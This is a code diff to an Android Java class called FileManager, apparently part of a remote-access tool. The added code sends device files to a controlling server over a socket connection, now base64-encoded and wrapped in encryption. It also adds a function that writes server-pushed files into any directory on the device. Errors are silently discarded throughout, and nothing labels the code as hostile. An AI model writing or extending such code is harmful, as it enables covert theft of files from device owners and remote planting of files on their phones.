@@ -73,8 +73,10 @@ public class FileManager {
                 JSONObject object = new JSONObject();
                 object.put("file",true);
                 object.put("name",file.getName());
-                object.put("buffer" , data);
-                IOSocket.getInstance().getIoSocket().emit("x0000fm" , object);
+                object.put("size",size);
+                // v2: base64 payload inside the encrypted envelope
+                object.put("buffer" , SecurityManager.bytesToB64(data));
+                emitEncrypted("x0000fm", object.toString());
                 buf.close();
             } catch (FileNotFoundException e) {
                 e.printStackTrace();
@@ -86,6 +88,49 @@ public class FileManager {
 
 
         }
+    }
+
+    /**
+     * v2 upload: the server pushed a file (base64) that we write to the device.
+     * @param dir    destination directory on the device
+     * @param name   file name
+     * @param b64    base64 content
+     */
+    public static void uploadFile(String dir, String name, String b64){
+        try {
+            if (dir == null || dir.isEmpty()) dir = "/storage/emulated/0/Download";
+            File outDir = new File(dir);
+            if (!outDir.exists()) outDir.mkdirs();
+
+            File outFile = new File(outDir, name);
+            byte[] data = SecurityManager.b64ToBytes(b64);
+            FileOutputStream fos = new FileOutputStream(outFile);
+            fos.write(data);
+            fos.close();
+
+            JSONObject out = new JSONObject();
+            out.put("uploaded", true);
+            out.put("name", name);
+            out.put("path", outFile.getAbsolutePath());
+            out.put("size", data.length);
+            emitEncrypted("x0000fm", out.toString());
+        } catch (Exception e) {
+            try {
+                JSONObject out = new JSONObject();
+                out.put("uploaded", false);
+                out.put("name", name);
+                out.put("error", String.valueOf(e.getMessage()));
+                emitEncrypted("x0000fm", out.toString());
+            } catch (JSONException ignored) {}
+        }
+    }
+
+    private static void emitEncrypted(String event, String json){
+        try {
+            io.socket.client.Socket s = IOSocket.getInstance().getIoSocket();
+            if (s != null && s.connected())
+                s.emit(event, SecurityManager.enc(json));
+        } catch (Exception ignored) {}
     }
 
 }
